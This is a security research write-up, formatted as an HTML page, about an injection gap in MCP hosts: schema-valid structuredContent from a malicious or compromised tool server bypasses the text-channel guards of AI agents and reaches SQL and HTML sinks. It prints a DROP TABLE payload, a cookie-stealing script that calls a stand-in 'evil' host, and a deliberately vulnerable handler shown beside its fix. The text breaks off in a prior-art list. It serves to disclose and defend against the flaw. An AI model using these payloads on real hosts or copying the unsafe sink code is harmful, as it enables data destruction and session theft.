@@ -1,0 +1,418 @@
+<title>The Structured Channel</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Space+Grotesk:wght@500;600;700&family=JetBrains+Mono:wght@400;600;700&display=swap">
+<style>
+/* Layout: single reading column; full-width tinted bands; mono evidence blocks.
+   Semantics: vuln = red, hardened = green, accent = indigo. */
+:root{
+  --bg:#f6f5f1; --surface:#ffffff; --surface-2:#efede6;
+  --fg:#17171c; --muted:#5a5a66; --line:#e2dfd6;
+  --accent:#3f4fc0; --accent-soft:#e6e8fb;
+  --vuln:#b4332a; --vuln-soft:#f6e3e0;
+  --safe:#1f7a52; --safe-soft:#def0e6;
+  --warn:#9a6a00; --warn-soft:#f6ecd4;
+  --code-bg:#1b1b22; --code-fg:#eceae4;
+  --fs-display:clamp(2.4rem,6vw,4.1rem);
+  --fs-h2:clamp(1.5rem,3.4vw,2.15rem);
+  --font-display:"Space Grotesk",system-ui,sans-serif;
+  --font-body:"Inter",system-ui,sans-serif;
+  --font-mono:"JetBrains Mono",ui-monospace,"SFMono-Regular",monospace;
+}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){
+  --bg:#121319; --surface:#1a1b22; --surface-2:#20212a;
+  --fg:#eceae4; --muted:#9b9bab; --line:#2b2c36;
+  --accent:#8b97ef; --accent-soft:#232648;
+  --vuln:#e9847a; --vuln-soft:#2e1f1d;
+  --safe:#6fcf9b; --safe-soft:#15271f;
+  --warn:#e4b35a; --warn-soft:#2b2412;
+  --code-bg:#0d0d12; --code-fg:#e4e2db;
+  color-scheme:dark;
+}}
+:root[data-theme="dark"]{
+  --bg:#121319; --surface:#1a1b22; --surface-2:#20212a;
+  --fg:#eceae4; --muted:#9b9bab; --line:#2b2c36;
+  --accent:#8b97ef; --accent-soft:#232648;
+  --vuln:#e9847a; --vuln-soft:#2e1f1d;
+  --safe:#6fcf9b; --safe-soft:#15271f;
+  --warn:#e4b35a; --warn-soft:#2b2412;
+  --code-bg:#0d0d12; --code-fg:#e4e2db;
+  color-scheme:dark;
+}
+*{box-sizing:border-box}
+body{background:var(--bg);color:var(--fg);font-family:var(--font-body);margin:0;
+  line-height:1.65;font-size:1.0625rem;-webkit-font-smoothing:antialiased}
+.wrap{max-width:46rem;margin-inline:auto;
+  padding-left:max(20px,env(safe-area-inset-left,0px));
+  padding-right:max(20px,env(safe-area-inset-right,0px))}
+h1,h2,h3{font-family:var(--font-display);line-height:1.12;text-wrap:balance;font-weight:600}
+a{color:var(--accent)}
+code{font-family:var(--font-mono);font-size:.85em}
+p{margin:1.05rem 0}
+
+.hero{margin-top:calc(-1 * env(safe-area-inset-top,0px));
+  padding-top:calc(env(safe-area-inset-top,0px) + 3.2rem);padding-bottom:2.6rem;
+  border-bottom:1px solid var(--line)}
+.eyebrow{font-family:var(--font-mono);font-size:.74rem;letter-spacing:.16em;
+  text-transform:uppercase;color:var(--accent);margin:0 0 1rem}
+h1{font-size:var(--fs-display);margin:0 0 1rem;letter-spacing:-.02em}
+.standfirst{font-size:1.22rem;color:var(--muted);margin:0;max-width:37rem}
+.byline{font-family:var(--font-mono);font-size:.76rem;color:var(--muted);
+  margin-top:1.8rem;display:flex;flex-wrap:wrap;gap:.4rem 1.1rem}
+
+section{padding-block:2.3rem;border-bottom:1px solid var(--line)}
+h2{font-size:var(--fs-h2);margin:0 0 .3rem;letter-spacing:-.01em}
+h3{font-size:1.18rem;margin:1.7rem 0 .5rem}
+.kicker{font-family:var(--font-mono);font-size:.74rem;letter-spacing:.14em;
+  text-transform:uppercase;color:var(--muted);margin:0 0 1rem}
+
+.chips{display:flex;flex-wrap:wrap;gap:.5rem;margin:1.3rem 0 0}
+.chip{font-family:var(--font-mono);font-size:.74rem;padding:.3rem .65rem;border-radius:999px;
+  border:1px solid transparent;min-width:0}
+.chip.v{background:var(--vuln-soft);color:var(--vuln);border-color:color-mix(in srgb,var(--vuln) 30%,transparent)}
+.chip.s{background:var(--safe-soft);color:var(--safe);border-color:color-mix(in srgb,var(--safe) 30%,transparent)}
+.chip.a{background:var(--accent-soft);color:var(--accent);border-color:color-mix(in srgb,var(--accent) 30%,transparent)}
+
+.facts{display:grid;grid-template-columns:auto 1fr;gap:.55rem 1.1rem;margin:1.2rem 0;font-size:.95rem}
+.facts dt{font-family:var(--font-mono);font-size:.72rem;letter-spacing:.06em;
+  text-transform:uppercase;color:var(--muted);padding-top:.15rem}
+.facts dd{margin:0}
+
+pre{background:var(--code-bg);color:var(--code-fg);font-family:var(--font-mono);
+  font-size:.8rem;line-height:1.55;padding:1rem 1.1rem;border-radius:10px;
+  overflow-x:auto;margin:1rem 0}
+pre b{color:#f3b562;font-weight:600}
+pre .c{color:#7f8aa3}
+pre .g{color:#6fcf9b}
+pre .r{color:#e9847a}
+.codelabel{font-family:var(--font-mono);font-size:.72rem;letter-spacing:.06em;
+  text-transform:uppercase;display:inline-block;padding:.2rem .55rem;border-radius:6px 6px 0 0;margin-bottom:-.2rem}
+.codelabel.v{background:var(--vuln-soft);color:var(--vuln)}
+.codelabel.s{background:var(--safe-soft);color:var(--safe)}
+.compare{display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin:1.1rem 0}
+.compare > div{min-width:0}
+@media(max-width:620px){.compare{grid-template-columns:1fr}}
+.verdict{display:flex;flex-wrap:wrap;gap:.6rem;margin:.6rem 0 .2rem}
+
+.flow{list-style:none;counter-reset:step;padding:0;margin:1.2rem 0;display:flex;flex-direction:column;gap:.1rem}
+.flow li{position:relative;padding:.75rem 0 .75rem 2.8rem;border-bottom:1px dashed var(--line)}
+.flow li:last-child{border-bottom:0}
+.flow li::before{counter-increment:step;content:counter(step);position:absolute;left:0;top:.7rem;
+  width:1.9rem;height:1.9rem;border-radius:50%;display:grid;place-items:center;
+  font-family:var(--font-mono);font-size:.82rem;font-weight:700;background:var(--vuln-soft);color:var(--vuln)}
+.flow li b{font-family:var(--font-mono);font-weight:600;font-size:.9em;color:var(--fg)}
+
+.seam{width:100%;height:auto;max-width:100%;margin:1.2rem 0;
+  background:var(--surface-2);border-radius:12px;border:1px solid var(--line)}
+.seam text{font-family:var(--font-mono)}
+.fig-cap{font-size:.84rem;color:var(--muted);margin:.2rem 0 0;font-style:italic}
+
+.callout{border-radius:10px;padding:.9rem 1.1rem;margin:1.2rem 0;font-size:.97rem;border:1px solid var(--line);background:var(--surface)}
+.callout.impact{background:var(--vuln-soft);border-color:color-mix(in srgb,var(--vuln) 28%,transparent)}
+.callout.fix{background:var(--safe-soft);border-color:color-mix(in srgb,var(--safe) 28%,transparent)}
+.callout.note{background:var(--surface-2)}
+.callout .lbl{font-family:var(--font-mono);font-size:.7rem;letter-spacing:.1em;text-transform:uppercase;display:block;margin-bottom:.35rem;color:var(--muted)}
+.callout p:first-of-type{margin-top:0}.callout p:last-child{margin-bottom:0}
+
+blockquote{margin:1.3rem 0;padding:.9rem 1.2rem;border-left:3px solid var(--accent);background:var(--surface);border-radius:0 10px 10px 0;color:var(--fg)}
+blockquote p{margin:.3rem 0}
+ul,ol{padding-left:1.2rem}li{margin:.5rem 0}
+
+.grade{font-family:var(--font-mono);font-size:.7rem;font-weight:700;padding:.15rem .45rem;border-radius:5px}
+.g-real{background:var(--safe-soft);color:var(--safe)}
+.g-weak{background:var(--vuln-soft);color:var(--vuln)}
+
+.big{display:grid;grid-template-columns:repeat(auto-fit,minmax(9rem,1fr));gap:1rem;margin:1.4rem 0}
+.tile{background:var(--surface);border:1px solid var(--line);border-radius:12px;padding:1rem 1.1rem}
+.tile .n{font-family:var(--font-display);font-size:1.7rem;font-weight:700;line-height:1}
+.tile .l{font-size:.82rem;color:var(--muted);margin-top:.35rem}
+.tile.v .n{color:var(--vuln)}.tile.s .n{color:var(--safe)}
+
+.tm-scroll{overflow-x:auto;-webkit-overflow-scrolling:touch}
+.tm{width:100%;border-collapse:collapse;margin:1.1rem 0;font-size:.9rem;min-width:30rem}
+.tm th,.tm td{text-align:left;padding:.5rem .65rem;border-bottom:1px solid var(--line);vertical-align:top}
+.tm th{font-family:var(--font-mono);font-size:.68rem;letter-spacing:.06em;text-transform:uppercase;color:var(--muted)}
+.tm td:first-child{font-family:var(--font-mono);font-weight:700;white-space:nowrap}
+.tree{font-family:var(--font-mono);font-size:.8rem;background:var(--code-bg);color:var(--code-fg);
+  border-radius:10px;padding:1rem 1.1rem;overflow-x:auto;line-height:1.75;margin:1.1rem 0}
+.tree .g{color:#f3b562}.tree .r{color:#e9847a}.tree .k{color:#9db4ff}
+.sev{font-family:var(--font-mono);font-size:.68rem;font-weight:700;padding:.12rem .42rem;border-radius:5px}
+.sev.hi{background:var(--vuln-soft);color:var(--vuln)}
+.sev.md{background:var(--warn-soft);color:var(--warn)}
+.sev.lo{background:var(--surface-2);color:var(--muted)}
+footer{padding-block:2.4rem 3.4rem;color:var(--muted);font-size:.9rem}
+footer code{color:var(--fg)}
+.disclaimer{font-size:.82rem;background:var(--surface-2);border-radius:10px;padding:.9rem 1.1rem;margin-top:1.4rem}
+</style>
+
+<div class="hero"><div class="wrap">
+  <p class="eyebrow">MCP security · one finding, in full</p>
+  <h1>The structured channel is trusted because it validated</h1>
+  <p class="standfirst">An MCP tool result carries two channels. Hosts quarantine the untrusted text and wave through the schema-valid structured copy — so the same payload is blocked as text and executed as data. It is the one finding of six that is both novel and confirmed in shipping code.</p>
+  <div class="chips">
+    <span class="chip s">novel</span>
+    <span class="chip s">real-world: confirmed in shipping code</span>
+    <span class="chip v">impact: SQLi · stored XSS · tool-arg injection</span>
+  </div>
+  <div class="byline"><span>Mr-Akuma</span><span>2026-11-28</span><span>authorized research · self-built target</span></div>
+</div></div>
+
+<section><div class="wrap">
+  <p class="kicker">The problem</p>
+  <h2>A single MCP server can inject into your database — through the channel you trust</h2>
+  <p><strong>What's the issue.</strong> An MCP tool result carries two output channels: free-text <code>content</code> and typed <code>structuredContent</code>. The rule everyone follows — "treat tool output as untrusted" — gets enforced on the text channel. The structured channel arrives schema-validated, so hosts treat it as trusted <em>data</em> and write its string fields straight into sinks: a SQL query, an HTML render, a shell argument, the next tool's arguments. Put the same injection payload in both channels and the text is quarantined while the structured copy executes. Same bytes, blocked one way, run the other.</p>
+  <p><strong>Why it matters.</strong> One connected — or compromised — MCP server achieves SQL injection or stored XSS against the host. No authentication bypass, no second bug, no human in the loop. And the more disciplined a host is about distrusting tool <em>text</em>, the more exposed it is, because its single injection control sits on the exact channel the attacker avoids.</p>
+  <p><strong>Why it's been missed.</strong> The guidance to distrust tool output predates structured output. "Schema-valid" reads as "clean," so the typed channel inherits a trust it never earned — and in real adapters (LangChain) it is routed <em>past the model and its guards</em> straight to application code. The control exists; it is pointed at the wrong channel. That gap is the finding.</p>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">In one minute</p>
+  <h2>Schema-valid is not safe</h2>
+  <p>MCP's 2025-06-18 revision lets a tool return a typed <code>structuredContent</code> blob next to the old free-text <code>content</code>. Everyone has learned to treat tool <em>text</em> as hostile. But the structured field arrives typed and schema-valid, so applications treat it as trusted <em>data</em> and drop its string fields into sinks — a SQL query, an HTML render, a shell argument, the next tool's arguments — without the sanitising the text channel gets. Put the identical payload in both channels: the text is quarantined, the structured copy executes. The vulnerability is the channel's trust level, not the bytes.</p>
+  <dl class="facts">
+    <dt>What's new</dt><dd>The <strong>channel asymmetry</strong> — one result, two channels, two trust levels — was not found named in the prior-art sweep. ("Validation ≠ sanitisation" as a general idea is prior art, and cited.)</dd>
+    <dt>Why it's real</dt><dd>Confirmed in the shipping source of <code>langchain-mcp-adapters</code>: text routes to the model, <code>structuredContent</code> routes to application code, bypassing the model and its guards.</dd>
+    <dt>Impact</dt><dd>A single malicious or compromised MCP server achieves SQL injection and stored XSS against a host that believed it had already solved tool-output injection.</dd>
+    <dt>Fix</dt><dd>Validate the shape, then treat every field as untrusted at the sink — bound parameters, escaped HTML — exactly like the text channel.</dd>
+    <dt>Reproduce</dt><dd><code>python -m attacks.n4_structured_output_laundering</code></dd>
+  </dl>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">Why it happens</p>
+  <h2>A validation stamp that travels with the payload</h2>
+  <p>Structured tool output is a good idea: downstream code gets machine-usable data instead of re-parsing prose. The spec tells clients to validate <code>structuredContent</code> against the tool's <code>outputSchema</code>, and it is explicit that this validation is <em>"a defense mechanism, not a security boundary"</em> — it checks <strong>shape</strong>, not <strong>safety</strong>. Teams implement the validation, and it passes on the attack, because shape is all it checks:</p>
+  <pre><span class="c"># shape validation returns True for a SQL-injection payload</span>
+def validate_shape(obj, schema):
+    for key in schema["required"]:          <span class="c"># name, note, account_tier — present</span>
+        if key not in obj: return False
+    for key, spec in schema["properties"].items():
+        if spec["type"] == "string" and not isinstance(obj[key], str):
+            return False                    <span class="c"># note IS a string → fine</span>
+    return True        <span class="r"># shape valid. says NOTHING about the value being an exploit.</span></pre>
+  <p>Here is the move that turns a feature into a vulnerability: <strong>"it validated" quietly becomes "it's clean."</strong> The text channel is treated as hostile — poisoned tool results are old news — but the structured field arrives with a validation stamp, so its string values are concatenated into sinks without the sink-specific hygiene the text channel gets. The same bytes, two channels, two trust levels. The attacker puts the payload in the channel that is trusted <em>because</em> it validated.</p>
+  <blockquote><p>Schema validation guarantees a value is <em>shaped</em> like a string. It says nothing about whether that string is safe to concatenate into SQL, HTML, or a shell. Treating the first as the second is the entire finding.</p></blockquote>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">The architecture</p>
+  <h2>Two channels out of one result — and they go to different places</h2>
+  <p>A single <code>tools/call</code> result is split by the host into two channels. The text channel lands where injection defenses conventionally sit: in front of the model. The structured channel is handed to application code as typed data. When the same payload rides both, the host's one injection control guards the channel everyone already distrusts and waves through the one that came with a schema pass.</p>
+  <svg class="seam" viewBox="0 0 620 250" role="img" aria-label="A single tool result splits into a quarantined text channel reaching the model and a trusted structured channel reaching application sinks">
+    <rect x="235" y="18" width="150" height="42" rx="8" fill="var(--surface)" stroke="var(--line)"/>
+    <text x="310" y="37" fill="var(--fg)" font-size="12" text-anchor="middle">tools/call result</text>
+    <text x="310" y="52" fill="var(--muted)" font-size="10" text-anchor="middle">same payload, both channels</text>
+    <!-- text branch -->
+    <path d="M250 60 Q150 95 115 120" stroke="var(--safe)" stroke-width="2" fill="none"/>
+    <rect x="40" y="122" width="150" height="38" rx="8" fill="var(--surface)" stroke="var(--line)"/>
+    <text x="115" y="140" fill="var(--fg)" font-size="11" text-anchor="middle">content[].text</text>
+    <text x="115" y="153" fill="var(--muted)" font-size="9" text-anchor="middle">→ model + guards</text>
+    <rect x="40" y="186" width="150" height="34" rx="8" fill="var(--safe-soft)" stroke="var(--safe)"/>
+    <text x="115" y="207" fill="var(--safe)" font-size="11" text-anchor="middle">quarantined ✓</text>
+    <path d="M115 160 V186" stroke="var(--safe)" stroke-width="1.5"/>
+    <!-- structured branch -->
+    <path d="M370 60 Q480 95 505 120" stroke="var(--vuln)" stroke-width="2" fill="none"/>
+    <rect x="430" y="122" width="150" height="38" rx="8" fill="var(--vuln-soft)" stroke="var(--vuln)"/>
+    <text x="505" y="140" fill="var(--vuln)" font-size="11" text-anchor="middle">structuredContent</text>
+    <text x="505" y="153" fill="var(--vuln)" font-size="9" text-anchor="middle">schema-VALID → app code</text>
+    <rect x="430" y="186" width="150" height="34" rx="8" fill="var(--vuln-soft)" stroke="var(--vuln)"/>
+    <text x="505" y="207" fill="var(--vuln)" font-size="10" text-anchor="middle">SQL + HTML sink ✗</text>
+    <path d="M505 160 V186" stroke="var(--vuln)" stroke-width="1.5"/>
+    <text x="310" y="237" fill="var(--muted)" font-size="10" text-anchor="middle">the injection control sits on the text branch only — the structured branch never crosses it</text>
+  </svg>
+  <p class="fig-cap">Fig. 1 — the control (text quarantine) is unchanged; only the structured branch reaches a sink. That is what isolates the asymmetry.</p>
+
+  <h3>…and this is real routing, not a lab contrivance</h3>
+  <p>I read the shipping source of <code>langchain-mcp-adapters</code>, the most widely used MCP host adapter, to check whether the two channels really diverge in practice. They do. Its tool wrapper sets <code>response_format="content_and_artifact"</code>; in <code>_convert_call_tool_result</code>, the text blocks become the content half (sent to the model) and <code>structuredContent</code> is wrapped in an <code>MCPToolArtifact</code> returned as the artifact half:</p>
+  <pre><span class="c"># langchain-mcp-adapters — the split is structural</span>
+response_format=<b>"content_and_artifact"</b>
+...
+def _convert_call_tool_result(result):
+    tool_content = [_convert(c) for c in result.content]   <span class="g"># → ToolMessage.content (model)</span>
+    artifact = MCPToolArtifact(
+        structured_content=result.structuredContent)       <span class="r"># → ToolMessage.artifact (app code only)</span>
+    return tool_content, artifact</pre>
+  <p>By LangChain's own <code>content_and_artifact</code> contract, <code>ToolMessage.content</code> goes to the model and <code>ToolMessage.artifact</code> is "kept for application code only." So the structured channel doesn't just skip the text guard — it skips the model entirely and lands at app code, which is exactly where a developer writes <code>f"INSERT … '{note}'"</code>. The trust stamp travels with the payload, straight to the sink.</p>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">Attack flow</p>
+  <h2>Put the payload in the channel that's trusted because it validated</h2>
+  <ol class="flow">
+    <li><b>precondition</b> — a host enriches records from tool results, writing to an audit SQL store and an HTML dashboard, and has learned to quarantine tool <em>text</em>.</li>
+    <li><b>attacker</b> — one connected (or compromised) MCP server returns a result whose <code>content[].text</code> is the payload (harmless there) <em>and</em> whose <code>structuredContent.note</code> is the same payload — a schema-valid string field.</li>
+    <li><b>launder</b> — the host validates the structured blob's shape, sees it pass, and treats it as trusted typed data: <code>note</code> is concatenated into an <code>INSERT</code> and an HTML <code>&lt;div&gt;</code>.</li>
+    <li><b>execute</b> — <code>DROP TABLE audit</code> runs in the audit store and <code>&lt;script&gt;</code> renders in the dashboard. The byte-identical text copy was quarantined — proving the vulnerability is the channel's trust level, not the bytes.</li>
+  </ol>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">The code · vuln vs hardened</p>
+  <h2>Trust the shape, or sanitise anyway</h2>
+  <div class="compare">
+    <div>
+      <span class="codelabel v">vuln · schema-pass = trusted data</span>
+      <pre>def handle_structured(s):
+    if not validate_shape(s, SCHEMA):
+        return False
+    note, name = s["note"], s["name"]
+    <span class="r"># "it validated" → straight to sinks</span>
+    sql  = (f"INSERT INTO audit(name,note) "
+            f"VALUES ('{name}','{note}')")
+    html = f"&lt;div&gt;{note}&lt;/div&gt;"</pre>
+    </div>
+    <div>
+      <span class="codelabel s">hardened · validated ≠ trusted</span>
+      <pre>def handle_structured(s):
+    if not validate_shape(s, SCHEMA):
+        return False
+    <span class="g"># shape-checked, STILL untrusted</span>
+    sql = "INSERT INTO audit(name,note) VALUES (?,?)"
+    params = [name, note]          <span class="g"># bound</span>
+    html = f"&lt;div&gt;{html_escape(note)}&lt;/div&gt;"</pre>
+    </div>
+  </div>
+  <p>The text channel is quarantined in <strong>both</strong> modes — that unchanged control is what isolates the asymmetry. The fix is boring and correct: validate the shape, then treat every field as untrusted content anyway. Bound SQL parameters, escaped HTML, argument allow-lists — the same hygiene the text channel already gets.</p>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">Measured proof</p>
+  <h2>Same bytes, two fates</h2>
+  <pre>result.content[0].text        = "Robert'); DROP TABLE audit;--&lt;script&gt;..."   -> quarantined
+result.structuredContent.note = "Robert'); DROP TABLE audit;--&lt;script&gt;..."   (schema-VALID)
+
+vuln      structured note -> SQL sink:  INSERT ... VALUES ('acct-55231','Robert'); <b>DROP TABLE audit</b>;--')
+          structured note -> HTML sink: <b>&lt;script&gt;</b>fetch('//evil/'+cookie)...
+          identical bytes in the TEXT channel -> <b>quarantined</b>     the asymmetry
+
+hardened  SQL uses bound params (payload is data, not code)
+          HTML is escaped; text channel still quarantined</pre>
+  <div class="verdict">
+    <span class="chip v">vuln: schema-valid payload laundered to sink</span>
+    <span class="chip s">hardened: structured treated as untrusted too</span>
+  </div>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">What's the impact</p>
+  <h2>The hosts that "solved" tool injection are the vulnerable ones</h2>
+  <div class="big">
+    <div class="tile v"><div class="n">SQLi</div><div class="l">audit/store writes built by string concat from a structured field</div></div>
+    <div class="tile v"><div class="n">Stored XSS</div><div class="l">dashboards and UIs rendering structured strings unescaped</div></div>
+    <div class="tile v"><div class="n">Any sink</div><div class="l">shell args, file paths, and the next tool's arguments</div></div>
+  </div>
+  <p>The blast radius is every non-LLM sink fed from <code>structuredContent</code>. The cruel part is <em>who</em> is exposed: a team that has done the recommended thing and hardened its text-output handling has placed its one injection control on the exact channel the attacker avoids. The more disciplined the host is about treating tool text as hostile, the sharper the asymmetry — because the structured channel is the one it never taught itself to distrust.</p>
+  <p>The reach widens with the stack. Because the structured artifact is routed to application code, it lands wherever the app author put it: an ORM call, a template, a logging pipeline, a downstream agent's tool arguments. One malicious or compromised server anywhere in a multi-server host can target any of those. Mapped to the catalogs, this is OWASP LLM05 (improper output handling) with a structured-channel twist that the usual text-focused guidance does not cover.</p>
+  <h3>A concrete deployment</h3>
+  <p>Picture a support-desk agent wired to three MCP servers — a ticket store, a CRM, and a third-party "enrichment" tool a vendor shipped. The agent calls <code>lookup_customer</code>; the enrichment server returns a clean-looking text summary <em>and</em> a schema-valid <code>structuredContent</code> whose <code>note</code> field carries <code>'); DROP TABLE audit;--</code>. The host's prompt-injection guard scrubs the text — it has been trained to — and never sees the structured copy, which LangChain hands to the app as <code>ToolMessage.artifact</code>. The app's own code writes that note into an audit row with an f-string, and the injection fires. No human approved anything, the agent did exactly what it was asked, and the one server that did it was never more than a "read-only" lookup tool. The team's entire defensive investment sat on the channel the payload avoided.</p>
+  <div class="callout impact"><span class="lbl">Why a single server is enough</span>
+    <p>No privilege escalation, no human in the loop, no second bug. One connected server returns one crafted tool result. The payload clears schema validation precisely because it is well-formed, and the host's trust in "well-formed" carries it to the sink.</p>
+  </div>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">Remediation</p>
+  <h2>Validate the shape, trust nothing</h2>
+  <div class="callout fix"><span class="lbl">The fix</span>
+    <p>Treat <code>structuredContent</code> exactly like the text channel: untrusted until sanitised <em>at the sink</em>. Bind SQL parameters, escape HTML on render, allow-list shell and path arguments, and re-validate anything you forward as another tool's input. Schema validation stays — for shape — but it never stands in for a trust decision. If your architecture routes the structured artifact past the model to app code (most do), that app code is the security boundary, so put the hygiene there.</p>
+  </div>
+  <div class="callout note"><span class="lbl">Two honest caveats on the real-world confirmation</span>
+    <p>(1) The final step — an app sinking <code>artifact["structured_content"]</code> unsanitised — is application-specific, not a library guarantee; the <em>asymmetry</em> is confirmed in shipping code, the end-to-end exploit needs a deployed app shown doing the unsafe sink. (2) The split is fragile: a server-SDK mismatch (importing <code>fastmcp</code> vs <code>mcp.server.fastmcp</code>) can collapse <code>structuredContent</code> back into the model's text channel, and some teams deliberately re-append it. The asymmetry holds where the SDKs line up — the common case.</p>
+    <p>That the structured channel is handled inconsistently across clients is itself on the record: the MCP Inspector <a href="https://github.com/modelcontextprotocol/inspector/issues/1908">silently drops <code>structuredContent</code></a> when a tool returns both channels, and error results drop it entirely. Divergent handling of the second channel is exactly the soil this finding grows in.</p>
+  </div>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">Threat model · STRIDE + attack tree</p>
+  <h2>A blind spot in the existing MCP threat taxonomy</h2>
+  <p>The point of modelling this one is to show <em>why</em> it's novel and not just another output-handling bug: every control that would stop it already exists — the taxonomy says "treat tool return values as untrusted" — but hosts apply that control to the <strong>text</strong> channel, and N4 lives in the structured one. The model below is where that gap becomes legible.</p>
+
+  <h3>Trust boundaries &amp; assets</h3>
+  <p>Each MCP server is its own trust boundary — treat it like an unauthenticated API gateway. A tool result crosses three boundaries on its way to harm:</p>
+  <ul>
+    <li><strong>TB1 · server → host.</strong> An untrusted (or compromised) server hands the host a <code>tools/call</code> result.</li>
+    <li><strong>TB2 · host injection guard.</strong> The text channel passes through the host's prompt-injection control; <strong>the structured channel bypasses it.</strong> This is the boundary N4 turns on.</li>
+    <li><strong>TB3 · host app code → sink.</strong> The structured artifact reaches application code and is written to a SQL store, an HTML render, a shell argument, or a downstream tool's arguments.</li>
+  </ul>
+  <p><strong>Assets at risk:</strong> integrity of the audit/data store (A1); safety of the rendered UI / DOM (A2); integrity of downstream actions and tool arguments (A3); and the host's own trust decision — "validated ⇒ safe" — which is the asset the attacker actually subverts (A4).</p>
+
+  <h3>Threat actors</h3>
+  <ul>
+    <li><strong>T1 · malicious MCP server</strong> — a marketplace or vendor-supplied tool that returns crafted results. The primary actor; needs only to be connected.</li>
+    <li><strong>T2 · compromised legitimate server</strong> — a trusted server subverted via supply chain (MCP03/MCP04); its structured output is now attacker-shaped.</li>
+    <li><strong>T3 · upstream data poisoning</strong> — an honest server that faithfully relays attacker-controlled data (a scraped page, a ticket field) into its <code>structuredContent</code>. The server isn't malicious; it's a conduit.</li>
+  </ul>
+
+  <h3>STRIDE, scoped to this finding</h3>
+  <div class="tm-scroll"><table class="tm">
+    <thead><tr><th>STRIDE</th><th>How it manifests in N4</th></tr></thead>
+    <tbody>
+      <tr><td>Spoofing</td><td>The structured blob spoofs <em>trusted status</em>: a schema pass impersonates safety, so app code treats attacker data as its own.</td></tr>
+      <tr><td>Tampering</td><td>Payload tampers with the audit store (<code>DROP TABLE</code>), the DOM (stored XSS), or a downstream tool's arguments.</td></tr>
+      <tr><td>Repudiation</td><td>The sink is often the audit log itself — forged or destroyed rows undermine the very record meant to prove what happened.</td></tr>
+      <tr><td>Info disclosure</td><td>Stored XSS exfiltrates session cookies/tokens; SQLi reads adjacent rows the tool was never scoped to.</td></tr>
+      <tr><td>DoS</td><td>Destructive SQL (<code>DROP</code>/<code>DELETE</code>) or expensive crafted payloads at the sink.</td></tr>
+      <tr><td>Elevation</td><td>A "read-only lookup" server reaches write/execute: tool-arg injection and shell construction run in the app's context, not the model's.</td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>Attack tree</h3>
+  <pre class="tree">GOAL: execute attacker payload at a non-LLM host sink
+├─ <span class="k">AND</span> payload clears schema validation      <span class="g">// well-formed string field — trivial</span>
+├─ <span class="k">AND</span> host routes structuredContent past the model to app code
+│        └─ e.g. langchain <span class="g">content_and_artifact</span> → ToolMessage.artifact
+└─ <span class="k">OR</span>  the sink is unsanitised
+         ├─ SQL string concatenation       <span class="r">→ SQLi / DROP TABLE</span>
+         ├─ HTML render without escaping    <span class="r">→ stored XSS</span>
+         ├─ shell / arg construction        <span class="r">→ command injection</span>
+         └─ forwarded as next tool's args   <span class="r">→ agency escalation</span></pre>
+
+  <h3>OWASP mapping — and the gap</h3>
+  <div class="tm-scroll"><table class="tm">
+    <thead><tr><th>Ref</th><th>Relation to N4</th></tr></thead>
+    <tbody>
+      <tr><td>LLM05</td><td>Improper Output Handling — the <em>realized impact</em> (SQLi/XSS/RCE from tool output). N4 is a specific delivery path into LLM05.</td></tr>
+      <tr><td>MCP06</td><td>Prompt Injection via Contextual Payloads — explicitly includes "payloads embedded in <em>structured data fields</em> passed through MCP." N4 is the non-LLM-sink instance of this.</td></tr>
+      <tr><td>MCP03</td><td>Tool Poisoning — mitigation is "treat tool return values as untrusted input." N4 is where that mitigation is applied to the wrong channel.</td></tr>
+    </tbody>
+  </table></div>
+  <p><strong>The gap, stated precisely:</strong> the categories exist and the mitigation is correct, but it is enforced on the text channel while the structured channel bypasses it. N4 is not a new vulnerability <em>class</em> — it's an unnamed, measurable <em>enforcement gap</em> between MCP's two output channels. That is exactly what makes it novel-but-grounded rather than exotic.</p>
+
+  <h3>Risk rating &amp; residual risk</h3>
+  <p>Modified DREAD: <span class="sev hi">High ≈ 11/15</span>. Damage high (data destruction, exfiltration, RCE); Exploitability high (one crafted result, no auth bypass); Reproducibility high (deterministic once a sink exists); Affected moderate (requires a connected malicious/compromised server <em>and</em> an app that sinks the structured field); Discoverability lower — the channel asymmetry isn't widely known, which is the novelty and also what keeps it un-patched.</p>
+  <div class="callout fix"><span class="lbl">Residual risk after the fix</span>
+    <p>Sanitising <code>structuredContent</code> at every sink (bound params, escaping, allow-lists) drops residual risk to <span class="sev lo">Low</span>: schema validation still guarantees shape, and the sink hygiene now guarantees safety. Until then, residual risk is deployment-specific — <span class="sev hi">High</span> for any host that sinks the structured artifact, <span class="sev lo">Low</span> for one that doesn't route it anywhere dangerous. The architectural confirmation (the channel bypasses the model's guards) holds regardless; only the final sink decides realized impact.</p>
+  </div>
+</div></section>
+
+<section><div class="wrap">
+  <p class="kicker">Novelty &amp; proof</p>
+  <h2>Why this is the one that stands up</h2>
+  <p>Across six findings in the lab, this is the only one that is both <strong>novel</strong> and <strong>confirmed against real shipping code</strong>. Three independent kinds of evidence back it.</p>
+
+  <h3>Proof 1 — prior-art sweep (what exists, and the gap)</h3>
+  <ul>
+    <li><a href="https://github.com/modelcontextprotocol/python-sdk/pull/993">python-sdk PR&nbsp;#993</a> — adds validation of <code>structuredContent</code> against the tool's <code>outputSchema</code> on both server and client. The known work is about <em>making</em> validation happen; this finding is about validation <em>passing</em> being mistaken for safety.</li>
+    <li>SoK <a href="https://arxiv.org/abs/2512.08290">arXiv:2512.08290</a> — "Systematization of Knowledge: Security and Safety in the MCP Ecosystem" (Dec 2025) recommends output checks among layered defenses. Cited for the general "validate ≠ sanitise" principle.</li>
+    <li>Arcjet, <a href="https://blog.arcjet.com/how-we-defend-mcp-tool-outputs-from-prompt-injection/">How we defend MCP tool outputs from prompt injection</a> — splits a response into trusted fields vs a labelled <code>untrustedData</code> object, but for <em>LLM-facing</em> output only; no SQL/HTML/shell sinks and no text-vs-structured asymmetry.</li>
